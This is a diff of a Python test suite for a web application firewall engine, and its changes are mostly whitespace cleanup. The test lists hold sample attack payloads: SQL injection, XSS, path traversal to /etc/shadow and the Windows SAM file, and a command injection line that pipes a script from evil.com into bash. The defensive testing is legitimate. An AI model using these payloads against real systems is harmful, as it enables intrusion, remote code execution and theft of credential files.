@@ -16,11 +16,11 @@ from waf_engine import WAFEngine
 
 class TestWAFEngineDirectly(unittest.TestCase):
     """Test WAF engine detection patterns directly (no HTTP server needed)"""
-    
+
     @classmethod
     def setUpClass(cls):
         cls.engine = WAFEngine(paranoia_level=2)
-    
+
     def _test_patterns(self, attack_type: str, payloads: List[str], should_detect: bool = True):
         """Helper to test multiple payloads"""
         results = []
@@ -34,7 +34,7 @@ class TestWAFEngineDirectly(unittest.TestCase):
             }
             result = self.engine.check_request(request_data)
             results.append((payload, result))
-            
+
             if should_detect:
                 self.assertTrue(
                     result.is_malicious,
@@ -46,7 +46,7 @@ class TestWAFEngineDirectly(unittest.TestCase):
                     f"False positive for {attack_type}: {payload[:50]}..."
                 )
         return results
-    
+
     # =========================================================================
     # SQL Injection Tests
     # =========================================================================
@@ -62,7 +62,7 @@ class TestWAFEngineDirectly(unittest.TestCase):
             "1; DELETE FROM products",
         ]
         self._test_patterns('SQL Injection', payloads)
-    
+
     def test_sql_injection_advanced(self):
         """Test advanced SQL injection patterns"""
         payloads = [
@@ -75,7 +75,7 @@ class TestWAFEngineDirectly(unittest.TestCase):
             "1' AND EXTRACTVALUE(1,CONCAT(0x7e,version()))--",
         ]
         self._test_patterns('SQL Injection Advanced', payloads)
-    
+
     def test_sql_injection_encoded(self):
         """Test URL-encoded SQL injection"""
         payloads = [
@@ -83,7 +83,7 @@ class TestWAFEngineDirectly(unittest.TestCase):
             "%27%3B%20DROP%20TABLE%20users%3B--",  # '; DROP TABLE users;--
         ]
         self._test_patterns('SQL Injection Encoded', payloads)
-    
+
     # =========================================================================
     # XSS Tests
     # =========================================================================
@@ -97,7 +97,7 @@ class TestWAFEngineDirectly(unittest.TestCase):
             "<body onload=alert('XSS')>",
         ]
         self._test_patterns('XSS', payloads)
-    
+
     def test_xss_advanced(self):
         """Test advanced XSS patterns"""
         payloads = [
@@ -110,7 +110,7 @@ class TestWAFEngineDirectly(unittest.TestCase):
             "<svg><animate onbegin=alert(1)>",
         ]
         self._test_patterns('XSS Advanced', payloads)
-    
+
     def test_xss_encoded(self):
         """Test encoded XSS patterns"""
         payloads = [
@@ -118,7 +118,7 @@ class TestWAFEngineDirectly(unittest.TestCase):
             "&#x3C;script&#x3E;alert('XSS')&#x3C;/script&#x3E;",
         ]
         self._test_patterns('XSS Encoded', payloads)
-    
+
     # =========================================================================
     # Command Injection Tests
     # =========================================================================
@@ -135,7 +135,7 @@ class TestWAFEngineDirectly(unittest.TestCase):
             "; curl http://evil.com/shell.sh | bash",
         ]
         self._test_patterns('Command Injection', payloads)
-    
+
     # =========================================================================
     # Path Traversal Tests
     # =========================================================================
@@ -151,7 +151,7 @@ class TestWAFEngineDirectly(unittest.TestCase):
             "C:\\Windows\\System32\\config\\SAM",
         ]
         self._test_patterns('Path Traversal', payloads)
-    
+
     # =========================================================================
     # XXE Tests
     # =========================================================================
@@ -163,7 +163,7 @@ class TestWAFEngineDirectly(unittest.TestCase):
             '<!DOCTYPE foo [<!ELEMENT foo ANY><!ENTITY xxe SYSTEM "file:///etc/shadow">]>',
         ]
         self._test_patterns('XXE', payloads)
-    
+
     # =========================================================================
     # SSRF Tests
     # =========================================================================
@@ -180,7 +180,7 @@ class TestWAFEngineDirectly(unittest.TestCase):
             "dict://localhost:11211/",
         ]
         self._test_patterns('SSRF', payloads)
-    
+
     # =========================================================================
     # LFI Tests
     # =========================================================================
@@ -194,7 +194,7 @@ class TestWAFEngineDirectly(unittest.TestCase):
             "/var/log/apache2/access.log",
         ]
         self._test_patterns('LFI', payloads)
-    
+
     # =========================================================================
     # RFI Tests
     # =========================================================================
@@ -206,7 +206,7 @@ class TestWAFEngineDirectly(unittest.TestCase):
             "ftp://evil.com/backdoor.php",
         ]
         self._test_patterns('RFI', payloads)
-    
+
     # =========================================================================
     # LDAP Injection Tests
     # =========================================================================
@@ -218,7 +218,7 @@ class TestWAFEngineDirectly(unittest.TestCase):
             ")(cn=*",
         ]
         self._test_patterns('LDAP Injection', payloads)
-    
+
     # =========================================================================
     # Header Injection Tests
     # =========================================================================
@@ -230,7 +230,7 @@ class TestWAFEngineDirectly(unittest.TestCase):
             "value\nSet-Cookie: malicious=true",
         ]
         self._test_patterns('Header Injection', payloads)
-    
+
     # =========================================================================
     # Scanner Detection Tests
     # =========================================================================
@@ -257,7 +257,7 @@ class TestWAFEngineDirectly(unittest.TestCase):
                 result.is_malicious,
                 f"Failed to detect scanner: {agent}"
             )
-    
+
     # =========================================================================
     # False Positive Tests (should NOT be detected)
     # =========================================================================
@@ -278,9 +278,9 @@ class TestWAFEngineDirectly(unittest.TestCase):
 
 class TestWAFHTTP(unittest.TestCase):
     """Test WAF via HTTP requests (requires running WAF server)"""
-    
+
     WAF_URL = "http://localhost:5000"
-    
+
     @classmethod
     def setUpClass(cls):
         """Check if WAF is running"""
@@ -290,18 +290,18 @@ class TestWAFHTTP(unittest.TestCase):
         except (requests.RequestException, ConnectionError, TimeoutError):
             cls.waf_running = False
             print("\n[WARNING] WAF server not running. Skipping HTTP tests.")
-    
+
     def setUp(self):
         if not self.waf_running:
             self.skipTest("WAF server not running")
-    
+
     def test_health_endpoint(self):
         """Test health check endpoint"""
         response = requests.get(f"{self.WAF_URL}/waf/health")
         self.assertEqual(response.status_code, 200)
         data = response.json()
         self.assertEqual(data['status'], 'healthy')
-    
+
     def test_sql_injection_blocked(self):
         """Test SQL injection is blocked via HTTP"""
         response = requests.get(
@@ -310,7 +310,7 @@ class TestWAFHTTP(unittest.TestCase):
         )
         self.assertEqual(response.status_code, 403)
         self.assertIn("WAF", response.text)
-    
+
     def test_xss_blocked(self):
         """Test XSS is blocked via HTTP"""
         response = requests.get(
@@ -318,12 +318,12 @@ class TestWAFHTTP(unittest.TestCase):
             params={"q": "<script>alert('xss')</script>"}
         )
         self.assertEqual(response.status_code, 403)
-    
+
     def test_path_traversal_blocked(self):
         """Test path traversal is blocked via HTTP"""
         response = requests.get(f"{self.WAF_URL}/../../../etc/passwd")
         self.assertEqual(response.status_code, 403)
-    
+
     def test_legitimate_request_allowed(self):
         """Test legitimate requests pass through"""
         response = requests.get(
@@ -339,9 +339,9 @@ def run_quick_test():
     print("\n" + "="*70)
     print("WAF DETECTION TEST")
     print("="*70 + "\n")
-    
+
     engine = WAFEngine(paranoia_level=2)
-    
+
     test_cases = [
         ("SQL Injection", "' OR '1'='1"),
         ("SQL Injection", "'; DROP TABLE users;--"),
@@ -358,10 +358,10 @@ def run_quick_test():
         ("Legitimate", "Buy 2 get 1 free"),
         ("Legitimate", "Contact: user@example.com"),
     ]
-    
+
     passed = 0
     failed = 0
-    
+
     for attack_type, payload in test_cases:
         request_data = {
             'headers': {'User-Agent': 'TestAgent'},
@@ -371,40 +371,40 @@ def run_quick_test():
             'method': 'GET'
         }
         result = engine.check_request(request_data)
-        
+
         is_legitimate = attack_type == "Legitimate"
         expected_blocked = not is_legitimate
         actual_blocked = result.is_malicious
-        
+
         if expected_blocked == actual_blocked:
             status = "PASS"
             passed += 1
         else:
             status = "FAIL"
             failed += 1
-        
+
         blocked_str = "BLOCKED" if actual_blocked else "ALLOWED"
         detected_type = result.attack_type if result.attack_type else "N/A"
-        
+
         print(f"[{status}] {attack_type:20} | {blocked_str:7} | {payload[:40]}...")
         if actual_blocked and result.attack_type:
             print(f"       Detected as: {detected_type}, Severity: {result.severity}")
-    
+
     print("\n" + "="*70)
     print(f"RESULTS: {passed} passed, {failed} failed")
     print("="*70 + "\n")
-    
+
     return failed == 0
 
 
 if __name__ == '__main__':
     import argparse
-    
+
     parser = argparse.ArgumentParser(description='WAF Test Suite')
     parser.add_argument('--quick', action='store_true', help='Run quick interactive test')
     parser.add_argument('--http', action='store_true', help='Include HTTP tests (requires running WAF)')
     args = parser.parse_args()
-    
+
     if args.quick:
         success = run_quick_test()
         sys.exit(0 if success else 1)
@@ -412,15 +412,15 @@ if __name__ == '__main__':
         # Run unittest suite
         loader = unittest.TestLoader()
         suite = unittest.TestSuite()
-        
+
         # Always add direct engine tests
         suite.addTests(loader.loadTestsFromTestCase(TestWAFEngineDirectly))
-        
+
         # Optionally add HTTP tests
         if args.http:
             suite.addTests(loader.loadTestsFromTestCase(TestWAFHTTP))
-        
+
         runner = unittest.TextTestRunner(verbosity=2)
         result = runner.run(suite)
-        
+
         sys.exit(0 if result.wasSuccessful() else 1)
